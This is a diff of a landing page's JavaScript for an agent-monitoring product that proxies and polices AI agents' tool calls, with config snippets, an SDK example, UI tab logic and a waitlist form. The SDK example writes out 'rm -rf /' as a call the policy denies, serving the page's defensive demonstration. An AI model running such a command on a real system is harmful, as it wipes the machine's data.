-# Or manual entry in claude_desktop_config.json / Cursor mcp.json:
-{
+        // Pure JSON so it can be pasted straight into the config file
+        claude: `{
   "mcpServers": {
-    "secure-filesystem": {
+    "filesystem": {
       "command": "npx",
       "args": [
         "-y",
@@ -1572,44 +2182,81 @@ npx @agent-monitor/cli setup --auto
       ]
     }
   }
-}
-// Every tools/call and resources/read now traverses the 14-stage control boundary.`,
+}`,
 
-        sdk: `import { AgentInterceptor } from "@agent-monitor/agent";
+        cursor: `{
+  "mcpServers": {
+    "filesystem": {
+      "command": "npx",
+      "args": [
+        "-y",
+        "@agent-monitor/cli",
+        "mcp",
+        "proxy",
+        "--",
+        "npx",
+        "-y",
+        "@modelcontextprotocol/server-filesystem",
+        "/path/to/project"
+      ]
+    }
+  }
+}`,
+
+        sdk: `import { ActionInterceptor } from "@agent-monitor/agent";
 import { PolicyEngine } from "@agent-monitor/core";
+import { execSync } from "node:child_process";
 
-// Initialize universal boundary interceptor
-const interceptor = new AgentInterceptor({
-  sessionId: "session_prod_001",
-  workspaceRoot: process.cwd()
+// Universal boundary interceptor with the built-in default policy
+const interceptor = new ActionInterceptor({
+  sink: { emit: async (event) => console.log(event.type) },
+  policyEngine: new PolicyEngine(),
 });
 
-// Wrap any autonomous tool execution
-const result = await interceptor.invoke({
-  kind: "process.exec",
-  command: "npm test",
-  execute: async () => {
-    // Your raw execution here
-    return execAsync("npm test");
-  }
-});`,
+// Register any tool your agent can call
+interceptor.registerTool({
+  name: "run_command",
+  actionKind: "process.exec",
+  category: "process",
+  description: "Run a shell command",
+  parameters: { type: "object", properties: { command: { type: "string" } } },
+  execute: async ({ command }) => execSync(command, { encoding: "utf8" }),
+});
+
+const ctx = { sessionId: "ses_001", agentId: "my-agent", workspaceRoot: process.cwd() };
+
+await interceptor.invoke("run_command", { command: "git status" }, ctx); // ALLOW → runs
+await interceptor.invoke("run_command", { command: "rm -rf /" }, ctx);   // DENY → throws, never executes`,
       };
 
+      // File-location captions shown above each snippet
+      const tabCaptions = {
+        cli: "Run from any project directory. Requires Node.js 20+.",
+        claude:
+          'claude_desktop_config.json — macOS: ~/Library/Application Support/Claude/ · Windows: %APPDATA%\\Claude\\ — or run "npx @agent-monitor/cli setup --claude". Restart Claude Desktop afterwards.',
+        cursor:
+          '.cursor/mcp.json in your project (or ~/.cursor/mcp.json globally) — or run "npx @agent-monitor/cli setup --cursor".',
+        sdk: "npm i @agent-monitor/agent @agent-monitor/core",
+      };
+
+      const quickTabs = ["cli", "claude", "cursor", "sdk"];
       let currentTab = "cli";
 
       function setQuickTab(tab) {
         currentTab = tab;
-        ["cli", "cursor", "sdk"].forEach((t) => {
+        quickTabs.forEach((t) => {
           const btn = document.getElementById(`tab-${t}`);
+          btn.setAttribute("aria-selected", String(t === tab));
           if (t === tab) {
             btn.className =
-              "px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors";
+              "shrink-0 px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors";
           } else {
             btn.className =
-              "px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors";
+              "shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors";
           }
         });
         document.getElementById("quickCode").textContent = tabSnippets[tab];
+        document.getElementById("quickCaption").textContent = tabCaptions[tab];
       }
 
       function copyCurrentTabCode() {
@@ -1627,6 +2274,76 @@ const result = await interceptor.invoke({
         span.textContent = "Copied!";
         setTimeout(() => (span.textContent = "Copy"), 2000);
       }
+
+      // Product preview tabs (live feed mockup / audit verify output)
+      function setPreviewTab(tab) {
+        ["feed", "audit"].forEach((t) => {
+          const btn = document.getElementById(`ptab-${t}`);
+          const panel = document.getElementById(`ppanel-${t}`);
+          const active = t === tab;
+          btn.setAttribute("aria-selected", String(active));
+          btn.className = active
+            ? "shrink-0 px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors"
+            : "shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors";
+          panel.classList.toggle("hidden", !active);
+        });
+      }
+
+      // Mock approval in the feed preview
+      function resolvePreviewApproval(approved) {
+        document.getElementById("previewApprovalActions").classList.add("hidden");
+        const result = document.getElementById("previewApprovalResult");
+        result.classList.remove("hidden");
+        result.className = `text-[11px] font-semibold ${approved ? "text-emerald-700" : "text-rose-700"}`;
+        result.textContent = approved
+          ? "approval.resolved · approved → TOCTOU re-check passed → executing"
+          : "approval.resolved · denied → action.blocked (never executed)";
+        document
+          .getElementById("previewApproval")
+          .classList.replace("bg-amber-50/50", approved ? "bg-emerald-50/40" : "bg-rose-50/40");
+      }
+
+      // Pro waitlist: progressive enhancement over a plain Formspree POST
+      const waitlistForm = document.getElementById("waitlistForm");
+      waitlistForm.addEventListener("submit", async (event) => {
+        event.preventDefault();
+        const status = document.getElementById("waitlistStatus");
+        const submitBtn = document.getElementById("waitlistSubmit");
+        const submitLabel = document.getElementById("waitlistSubmitLabel");
+
+        submitBtn.disabled = true;
+        submitLabel.textContent = "Joining…";
+        status.className = "mt-3 text-xs text-center min-h-[1rem] text-ink-muted";
+        status.textContent = "";
+
+        try {
+          const response = await fetch(waitlistForm.action, {
+            method: "POST",
+            body: new FormData(waitlistForm),
+            headers: { Accept: "application/json" },
+          });
+
+          if (response.ok) {
+            waitlistForm.reset();
+            status.className = "mt-3 text-xs text-center min-h-[1rem] text-emerald-700 font-semibold";
+            status.textContent = "You're on the list. We'll be in touch.";
+          } else {
+            const data = await response.json().catch(() => null);
+            const message =
+              data && Array.isArray(data.errors) && data.errors.length
+                ? data.errors.map((e) => e.message).join(" ")
+                : "Something went wrong. Please try again.";
+            status.className = "mt-3 text-xs text-center min-h-[1rem] text-rose-700 font-semibold";
+            status.textContent = message;
+          }
+        } catch {
+          status.className = "mt-3 text-xs text-center min-h-[1rem] text-rose-700 font-semibold";
+          status.textContent = "Network error. Please check your connection and try again.";
+        } finally {
+          submitBtn.disabled = false;
+          submitLabel.textContent = "Join waitlist";
+        }
+      });
 
       // Initial load
       setQuickTab("cli");
